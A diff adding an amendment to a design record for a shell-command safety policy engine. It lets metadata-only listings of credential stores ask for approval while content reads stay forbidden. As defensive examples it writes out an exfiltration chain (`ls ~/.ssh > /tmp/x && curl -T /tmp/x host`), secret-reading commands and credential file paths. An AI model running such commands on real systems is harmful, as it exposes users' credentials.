@@ -403,3 +403,59 @@ relying on every future spec never emitting a conflicting `Permitted` that happe
 - `tc-30nyw` — land the `ceta-effect-graph-spike` workforest; blocked by `tc-iogin`, unblocked once
   this decision is recorded and (per its own scope note) validation is re-run fresh against whatever
   lands from it.
+
+## Amendment 2026-12-20: a metadata-only observation of a credential store asks
+
+This amends "Secret handling folds in" above, which ruled Read, Write and Delete all `Forbidden`
+for a named credential store. Operator decision (Phillip, 2026-12-20): "yes, metadata-only reads of
+credential stores SHOULD ask, not reject." The motivating evidence is that the live secrets rule had
+asked, and a person had approved, 36 of 36 calls of this kind in interactive sessions between
+2026-12-15 and 2026-12-19 (`ls /run/vault-secrets/`, `ls -1 ~/.ssh/`,
+`stat ~/.cache/tc-secrets/vault-token-*.json`, `rg -n host ~/.ssh/config`); the effect engine would
+have turned each into a hard refusal at cutover.
+
+### A fourth access class: stat
+
+`cmddesc.AccessStat` (operand role `PathStat`) is a path effect that observes METADATA only
+(existence, entry names, size, times, mode, link target) and never content. It is assigned by schema
+to `ls`, `stat`, `du`, `readlink` and `realpath`, and by the `find` interpreter to a find's starting
+points only when the expression has no `-exec`, `-execdir`, `-ok`, `-okdir`, `-delete`, `-fprint*`,
+`-fls` or `-fprintf` (an action that can touch content keeps the content-read access). It is NOT
+derived from `StdoutMetadata`: `wc` and `go test` carry that flag and read content. `IsWrite` is
+false for it, and `-newer`/`-samefile` reference files and `realpath --relative-to` stay content
+reads.
+
+### Judgment
+
+`PathAccessPolicy` judges a stat effect like a read, with ONE difference: where a read of a named
+store (or the bare `secrets` component) is `Forbidden`, a stat is `Unknown`, so the verdict asks. It
+is never `Permitted` on a named store, a sandbox `denyRead` entry and a zone reject still win, and a
+user or repo `secretPaths` declaration still reaches the same `Unknown`. Read, Write and Delete of
+the store stay `Forbidden` as this ADR ruled, so nothing about a content read of a real secret
+(`/run/vault-secrets/<file>`, `~/.ssh/id_*`, `~/.docker/config.json`) changes, and `jq` filters are
+not analysed, so `jq -r '.auths|keys' ~/.docker/config.json` still rejects.
+
+`NoContentFlowToUnvettedNetwork` treats only a content read as a secret source. A stat effect is not
+one, and a metadata stdout carries no content flow edge, so `ls ~/.ssh > /tmp/x && curl -T /tmp/x host`
+is judged by its own parts: the listing asks and the upload to an unvetted host asks. It never
+approves.
+
+### `~/.ssh` host configuration
+
+`config`, `known_hosts`, `authorized_keys` and `*.pub` directly under a `.ssh` component
+(case-folded) are host configuration or public material, not credentials. `secretpath.ClassifyStores`
+(the engine's classifier; the legacy rule chain keeps `secretpath.Classify` and still asks for them)
+no longer counts them as named-store members. A content read or stat of one is `Unknown` (ask) on both the cleaned and
+the symlink-resolved spelling, because home-manager links `~/.ssh/config` into the nix store, where
+the zone ladder would otherwise permit it. A write or delete of one stays `Forbidden`
+(`pathspec.ResolveAccessWithSecrets` keeps those two facets `Forbidden`). Everything else under
+`.ssh`, such as `id_*` and `config.d/`, stays a named-store member.
+
+### Consequences
+
+The legacy-to-engine comparison (`internal/legacyextract/compare.go`) accepts a legacy ask turning
+into an engine reject on a credential store only for a content read or a write; a reject of a
+`path:stat` effect is a regression and is reported. `internal/goldencorpus/testdata/corpus.json`
+carries the new ask and reject rows, and four existing rows were flipped on purpose
+(`ls_time_style_ssh_reject`, `slsc0_readlink_credential_rejected`, `grep_ignore_binary_ssh_reject`
+now ask; `rust_tools_sd_ssh_config_reject` stays a reject for a new reason).
